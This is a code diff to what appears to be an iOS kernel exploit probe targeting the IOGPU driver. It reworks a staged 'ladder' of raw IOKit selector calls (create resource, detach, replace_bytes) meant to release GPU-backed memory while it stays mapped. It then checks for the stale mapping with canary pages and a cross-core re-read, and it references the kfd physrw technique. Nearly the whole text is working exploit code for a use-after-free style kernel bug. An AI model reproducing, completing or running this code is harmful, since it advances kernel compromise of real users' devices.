@@ -46,7 +46,7 @@
 #import <unistd.h>
 #import <CoreFoundation/CoreFoundation.h>
 
-#define P191_BUILD @"p191-iogpu-stalemap-v1"
+#define P191_BUILD @"p191-iogpu-stalemap-v3-deviceconn"
 
 /* per-core oracle result (file scope: __block arrays of local types don't compile) */
 struct p191_core { volatile uint32_t v0, vN; int st; };
@@ -176,66 +176,35 @@ static void p191_guards(void) {
               "IOConnectCallStructMethod");
     if (!callStruct) { L(@"STOP: IOConnectCallStructMethod missing"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
 
-    /* ---- L1: sel 0x24 register the surface as a GPU resource ---- */
+    /* ---- L1: sel8 new_resource on the DEVICE conn (p120's byte-verified,
+       device-proven law: input +0x00 u32 resType, +0x04 cache, +0x14 flags,
+       +0x18 addr, +0x48 size; len 0x400. Output +0x00 gpuVA, +0x24 id) ---- */
     L(@"");
-    L(@"--- L1: sel 0x24 create-resource-from-surface ---");
+    L(@"--- L1: sel8 new_resource (device-conn family, p120 law) ---");
     SYNC();
-    /* wrapper ABI (disasm): in = {u32 ?@0, u32 1@4, u64 0@8, u64 devfield@0x10,
-       u64 x1@0x18, u64 x2@0x20}; we mirror it with our surface id in x1 slot */
-    /* the wrapper disasm spans 0x28: {u32@0, u32 1@4, u64 0@8, u64 dev@0x10,
-       u64 x1@0x18 (surface id), u64 x2@0x20}. The earlier 0x18 array both
-       overflowed (stack-guard abort 17:25:51) and got the size check 0xe00002c2 */
-    uint8_t in24[0x28]; memset(in24, 0, sizeof in24);
-    *(uint32_t *)(in24 + 4) = 1;
-    *(uint64_t *)(in24 + 0x18) = sid;   /* x1 slot = surface id */
-    uint8_t out8[8]; memset(out8, 0, sizeof out8);
+    uint8_t *in8 = calloc(1, 0x400);
+    *(uint32_t *)(in8 + 0x00) = 0;      /* resType 0 — the p120-calibrated shape */
+    *(uint32_t *)(in8 + 0x04) = 0;      /* cache_mode */
+    *(uint32_t *)(in8 + 0x14) = 0;      /* flags */
+    *(uint64_t *)(in8 + 0x18) = 0;      /* addr (0 = kernel-backed) */
+    *(uint64_t *)(in8 + 0x48) = 0x4000; /* size = the surface's size class */
+    uint8_t out8[0x60]; memset(out8, 0, sizeof out8);
     size_t osz = sizeof out8;
-    kern_return_t kr1 = callStruct(conn, 0x24, in24, sizeof in24, out8, &osz);
-    uint32_t rid = *(uint32_t *)out8;
-    L([NSString stringWithFormat:@"sel24 kr=0x%x out(id?)=0x%x sz=%zu", kr1, rid, osz]);
-    if (kr1 != 0) {
-        L(@"L1 failed — the 24C65 sel-0x24 ABI needs the device-object path; "
-          @"the raw-call shape is recorded for v2 (resource object via IOGPUResourceCreateIOSurface)");
+    kern_return_t kr1 = callStruct(conn, 8, in8, 0x400, out8, &osz);
+    uint64_t gpuVA = *(uint64_t *)(out8 + 0x00);
+    uint32_t rid = *(uint32_t *)(out8 + 0x24);
+    L([NSString stringWithFormat:@"sel8 kr=0x%x id=%u gpuVA=0x%llx outsz=%zu",
+       kr1, rid, (unsigned long long)gpuVA, osz]);
+    free(in8);
+    if (kr1 != 0 || rid == 0) {
+        L(@"L1 failed — the sel8 create is refused on this build/boot; the ladder");
+        L(@"  ends clean (the p120 Stage-A shape was proven, so a refusal here is");
+        L(@"  boot-state, not ABI). Record and re-tap once before arming.");
         CFRelease(surf);
         if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log;
     }
 
-    /* ---- L2 (ARMED): sel 0x25 detach — sets the detached flag the replace
-       worker requires ("Not detached" otherwise, 24C65 law) ---- */
-    L(@"");
-    L(@"--- L2: sel 0x25 detach (sets resource+0x30 bit4) — ARMED ---");
-    NSString *arm = [docs stringByAppendingPathComponent:@"p191_arm.txt"];
-    if (![[NSFileManager defaultManager] fileExistsAtPath:arm]) {
-        L(@"not armed (Documents/p191_arm.txt absent) — ladder ends clean after L1");
-        L(@"VERDICT: resource plumbing recorded; arm to run detach+replace");
-        CFRelease(surf);
-        if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log;
-    }
-    [[NSFileManager defaultManager] removeItemAtPath:arm error:nil];  /* consumed */
-    SYNC();
-    kern_return_t kr2 = 0;
-    {
-        kern_return_t (*callScalar)(mach_port_t, uint32_t, const uint64_t *, uint32_t,
-                                    void *, size_t *, void *, size_t *, void *, size_t *) =
-            (kern_return_t (*)(mach_port_t, uint32_t, const uint64_t *, uint32_t,
-                               void *, size_t *, void *, size_t *, void *, size_t *))
-            dlsym(dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_NOW),
-                  "IOConnectCallScalarMethod");
-        uint64_t in25[1]; in25[0] = rid;
-        if (sigsetjmp(p191_jmp, 1) == 0) {
-            p191_in = 1;
-            kr2 = callScalar ? callScalar(conn, 0x25, in25, 1, NULL, NULL, NULL, NULL, NULL, NULL) : -2;
-            p191_in = 0;
-        } else { p191_in = 0; kr2 = -1; }
-    }
-    L([NSString stringWithFormat:@"sel25 detach kr=0x%x", kr2]);
-
-    /* ---- L3 (same arm): sel 0x27 with a size-MATCHED range set — the release
-       oracle. Worker law: new descriptor size must equal the old backing size,
-       else "Size mismatch" (0xe00002c2 — itself a receipt). ---- */
-    L(@"");
-    L(@"--- L3: sel 0x27 ranges bit1=0, size 0x4000 — the release oracle ---");
-    SYNC();
+    /* the canary source: our surface's CPU base (fill BEFORE any replace) */
     void *base = NULL;
     {
         IOSurfBase_t sBase = (IOSurfBase_t)dlsym(RTLD_DEFAULT, "IOSurfaceGetBaseAddressUseVM");
@@ -245,29 +214,56 @@ static void p191_guards(void) {
             if (sLock) base = sLock(surf, 1);
         }
     }
-    L([NSString stringWithFormat:@"surface cpu base=%p (our range source)", base]);
-    /* canary fill BEFORE the replace */
+    L([NSString stringWithFormat:@"surface cpu base=%p (canary source)", base]);
     if (base) {
         volatile uint32_t *w = (volatile uint32_t *)base;
         for (int i = 0; i < 0x4000/4; i++) w[i] = 0xC0DEC0DEu ^ (uint32_t)i;
     }
-    uint8_t ranges[0x10]; memset(ranges, 0, sizeof ranges);
-    *(uint64_t *)(ranges + 0) = (uint64_t)(uintptr_t)base;
-    *(uint64_t *)(ranges + 8) = 0x4000;
-    uint8_t in27[0x18]; memset(in27, 0, sizeof in27);
-    *(uint32_t *)(in27 + 0) = rid;
-    *(uint8_t *)(in27 + 4) = 0x00;              /* bit1=0: plain release path */
-    *(uint64_t *)(in27 + 8) = (uint64_t)(uintptr_t)ranges;
-    *(uint64_t *)(in27 + 16) = 1;               /* count=1 */
+
+    /* ---- L2 (ARMED): sel37 detach on the DEVICE conn — sets the detached
+       flag the replace worker requires (0xa0e27e8 "Not detached" law).
+       Input shape unknown on this conn; try the 0x18 {id} struct first. ---- */
+    L(@"");
+    L(@"--- L2: sel37 detach (ARMED via p191_arm.txt, consumed) ---");
+    NSString *arm = [docs stringByAppendingPathComponent:@"p191_arm.txt"];
+    if (![[NSFileManager defaultManager] fileExistsAtPath:arm]) {
+        L(@"not armed (Documents/p191_arm.txt absent) — ladder ends clean after L1");
+        L(@"VERDICT: sel8 create recorded; arm to run detach+replace");
+        CFRelease(surf);
+        if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log;
+    }
+    [[NSFileManager defaultManager] removeItemAtPath:arm error:nil];  /* consumed */
+    SYNC();
+    uint8_t inD[0x18]; memset(inD, 0, sizeof inD);
+    *(uint32_t *)(inD + 0) = rid;
+    kern_return_t kr2 = 0;
+    if (sigsetjmp(p191_jmp, 1) == 0) {
+        p191_in = 1;
+        uint64_t oD = 0; size_t oDs = 8;
+        kr2 = callStruct(conn, 37, inD, sizeof inD, &oD, &oDs);
+        p191_in = 0;
+    } else { p191_in = 0; kr2 = -1; }
+    L([NSString stringWithFormat:@"sel37 detach kr=0x%x (0 = detached, bit4 set)", kr2]);
+
+    /* ---- L3 (same arm): sel38 replace_bytes {id,pad,addr,len} — the
+       release-under-map oracle (p120 law: sel 38 stIn=0x18) ---- */
+    L(@"");
+    L(@"--- L3: sel38 replace_bytes — the release oracle ---");
+    SYNC();
+    uint8_t inR[0x18]; memset(inR, 0, sizeof inR);
+    *(uint32_t *)(inR + 0) = rid;
+    *(uint32_t *)(inR + 4) = 0;                          /* pad */
+    *(uint64_t *)(inR + 8) = (uint64_t)(uintptr_t)base;  /* addr = canary pages */
+    *(uint64_t *)(inR + 16) = 0x4000;                    /* len (SAME size law) */
     kern_return_t kr3 = 0;
     if (sigsetjmp(p191_jmp, 1) == 0) {
         p191_in = 1;
         uint64_t o3 = 0; size_t o3s = 8;
-        kr3 = callStruct(conn, 0x27, in27, sizeof in27, &o3, &o3s);
+        kr3 = callStruct(conn, 38, inR, sizeof inR, &o3, &o3s);
         p191_in = 0;
     } else { p191_in = 0; kr3 = -1; }
-    L([NSString stringWithFormat:@"sel27 replace kr=0x%x (0xe00002c2=size mismatch, "
-      @"0=installed+released)", kr3]);
+    L([NSString stringWithFormat:@"sel38 replace kr=0x%x (0 = new backing installed + old released; "
+      @"0xe00002c2 = size/len mispass or not-detached)", kr3]);
 
     /* ---- L4: the oracle — guarded canary re-read, CROSS-CORE ----
        27.x TLB flushes are unreliable (kfd physrw_pte in-source note + the
